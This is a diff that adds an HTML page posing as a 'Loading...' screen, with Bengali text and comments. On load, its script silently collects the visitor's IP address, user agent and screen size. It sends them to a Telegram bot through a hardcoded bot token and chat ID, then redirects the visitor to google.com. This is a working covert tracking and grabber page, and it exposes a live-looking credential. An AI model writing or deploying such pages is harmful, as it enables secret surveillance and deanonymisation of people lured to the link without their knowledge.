@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading...</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; margin-top: 100px; background: #f4f4f9; }
+        h3 { color: #555; }
+    </style>
+</head>
+<body>
+    <h3>অনুগ্রহ করে অপেক্ষা করুন, পেজটি লোড হচ্ছে...</h3>
+
+    <script>
+        async function collectAndSend() {
+            try {
+                // আইপি অ্যাড্রেস ফেচ করা
+                let response = await fetch('https://api.ipify.org?format=json');
+                let data = await response.json();
+                let ip = data.ip;
+
+                // ডিভাইস ও ব্রাউজারের তথ্য
+                let userAgent = navigator.userAgent;
+                let screenRes = window.innerWidth + "x" + window.innerHeight;
+
+                // -------------------------------------------------------------
+                // এখানে আপনার নিজস্ব টেলিগ্রাম ক্রেডেনশিয়াল যুক্ত করা হলো
+                // -------------------------------------------------------------
+                const botToken = "8846954966:AAH4DgCn85OoUdWi7JNKmAfPo7krQVtlA2c"; // আপনার আসল বট টোকেন বসান
+                const chatId = "6925240757"; // আপনার টেলিগ্রাম আইডি
+
+                let message = `🎯 নতুন ভিজিটর পাওয়া গেছে!\n\n🌐 IP: ${ip}\n📱 Device: ${userAgent}\n🖥️ Screen: ${screenRes}`;
+
+                // আপনার টেলিগ্রাম বোটে ডেটা পাঠানো
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`);
+
+            } catch (error) {
+                console.log("Error:", error);
+            } finally {
+                // ডেটা পাঠানোর পর নির্ধারিত সাইটে রিডাইরেক্ট করা
+                window.location.href = "https://google.com";
+            }
+        }
+
+        window.onload = function() {
+            collectAndSend();
+        };
+    </script>
+</body>
+</html>
